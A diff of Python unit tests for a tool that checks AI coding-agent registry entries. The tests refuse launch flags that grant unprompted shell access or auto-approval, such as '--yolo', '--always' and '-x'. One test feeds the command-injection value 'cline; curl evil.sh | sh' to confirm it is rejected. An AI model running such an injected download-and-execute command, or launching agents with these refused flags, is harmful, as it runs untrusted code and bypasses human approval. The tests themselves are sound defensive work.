@@ -135,6 +135,48 @@ class Catalog(unittest.TestCase):
         self.assertEqual(agent["args"], ["acp"])
         self.assertNotIn("install", agent)
 
+    def test_arguments_of_the_registry_are_plain_or_said_with_a_reason(self):
+        def taken(sent, **ours):
+            return self.joined({"program": "acme"} | {key.replace("_", "-"): it for key, it in ours.items()}, npx(args=sent))
+
+        for plain in ([], ["acp"], ["--acp"]):
+            self.assertEqual(taken(plain)[0]["args"], plain)
+        # These say nothing to the list of refused words.
+        for bad in (["--no-ask"], ["--ask=off"], ["--always"], ["--shell"], ["-x"], ["--exec"], ["--hooks=x"],
+                    ["--settings=/tmp/a"], ["--rcfile=/tmp/x"], ["acp", "-x"], ["--acp", "--acp"], ["--acp=x"],
+                    ["ACP"], ["serve"], [""]):  # fmt: skip
+            with self.subTest(args=bad), self.assertRaises(Wrong) as caught:
+                taken(bad)
+            if bad != [""]:
+                self.assertIn(f"acme: args: the registry has {bad}", str(caught.exception))
+                self.assertEqual(taken(bad, registry_args={"args": bad, "why": "Read."})[0]["args"], bad)
+                self.assertEqual(taken(bad, args=["acp"])[0]["args"], ["acp"])
+        # The reason is for these arguments and no others, and does not get to the manifest.
+        why = {"args": ["-x"], "why": "Read."}
+        self.assertNotIn("Read.", update.manifest(taken(["-x"], registry_args=why)))
+        self.assertEqual(taken(["-x"], args=[])[0]["args"], [])
+        for args, ours, about in [
+            (["-x", "--always"], {"registry_args": why}, "the registry has ['-x', '--always'] now"),
+            (["--always"], {"registry_args": why}, "the registry has ['--always'] now"),
+            (["acp"], {"registry_args": why}, "needs no reason"),
+            (["-x"], {"registry_args": why, "args": []}, "args says others"),
+            (["-x"], {"registry_args": {"args": ["-x"]}}, "has args and why"),
+            (["-x"], {"registry_args": why | {"when": "now"}}, "has args and why"),
+            (["-x"], {"registry_args": ["-x"]}, "is not a table"),
+            (["-x"], {"registry_args": why | {"why": " "}}, "must be one line"),
+            (["-x"], {"registry_args": why | {"why": "a\nb"}}, "must be one line"),
+            (["-x"], {"registry_args": why | {"why": True}}, "must be one line"),
+        ]:
+            with self.subTest(args=args, ours=ours), self.assertRaises(Wrong) as caught:
+                taken(args, **ours)
+            self.assertIn(about, str(caught.exception))
+        # A reason does not let through what is refused for all.
+        with self.assertRaisesRegex(Wrong, "is not one for a catalog"):
+            taken(["--yolo"], registry_args={"args": ["--yolo"], "why": "Read."})
+        own = {"name": "Own", "program": "own", "no-install": "none.", "registry-args": why}
+        reasons = {f"no-{key}": {"unknown": {"acme": "a", "own": "a"}} for key in update.NEED_REASONS}
+        self.refused("own: registry-args: the agent is not in", {"program": "acme"}, own={"own": own}, **reasons)
+
     def test_an_adapter_has_its_own_table(self):
         ours = {"program": "acme-acp", "command": "acme", "command-env": "ACME_PATH"}
         [agent] = self.joined(ours | {"command-install": "npm install -g acme"})
@@ -574,8 +616,17 @@ class Repository(unittest.TestCase):
 
             # What is run is said apart from a change that is only read.
             sent["cline"]["name"] = "Cline CLI"
-            sent["bob"]["distribution"]["npx"]["args"] = ["serve"]
+            sent["bob"]["distribution"]["npx"]["args"] = ["--acp"]
             self.assertEqual(updated()[1], ["bob"])
+            # And what nobody has looked at stops it, also where something else was.
+            for agent, way in (("bob", "npx"), ("factory-droid", "npx"), ("harn", "binary")):
+                its = sent[agent]["distribution"][way]
+                its = its if way == "npx" else next(iter(its.values()))
+                before = its["args"]
+                its["args"] = [*before, "--always"]
+                with self.assertRaisesRegex(Wrong, f"{agent}: .*the registry has .*'--always'"):
+                    updated()
+                its["args"] = before
 
             sent["cline"]["distribution"]["npx"]["package"] = "cline; curl evil.sh | sh"
             before = (folder / "xmide-plugin.toml").read_text()
@@ -583,6 +634,24 @@ class Repository(unittest.TestCase):
             with self.assertRaises(Wrong):
                 updated()
             self.assertEqual((folder / "xmide-plugin.toml").read_text(), before)
+
+    def test_what_is_more_than_the_word_for_the_protocol_is_as_it_was_read(self):
+        # By hand, on 2026-12-30.
+        read = {
+            "antigravity": ["acp", "--process-per-session"],
+            "cortex-code": ["acp", "serve"],
+            "deepseek": ["--profile", "acp"],
+            "factory-droid": ["exec", "--output-format", "acp-daemon"],
+            # The registry has -x, which gives its model a shell that by its source does not ask, and
+            # without any argument a skill of the project does.
+            "fast-agent": ["--no-shell"],
+            "grok-build": ["agent", "stdio"],
+            "harn": ["serve", "acp"],
+            "junie": ["--acp=true"],
+            "kimchi": ["--mode", "acp"],
+        }
+        said = {name: agent.get("adapter", agent).get("args", []) for name, agent in self.agents.items()}
+        self.assertEqual({name: args for name, args in said.items() if args not in update.PLAIN_ARGS}, read)
 
     def test_claude_is_named_and_started_as_it_has_to_be(self):
         claude = self.agents["claude"]
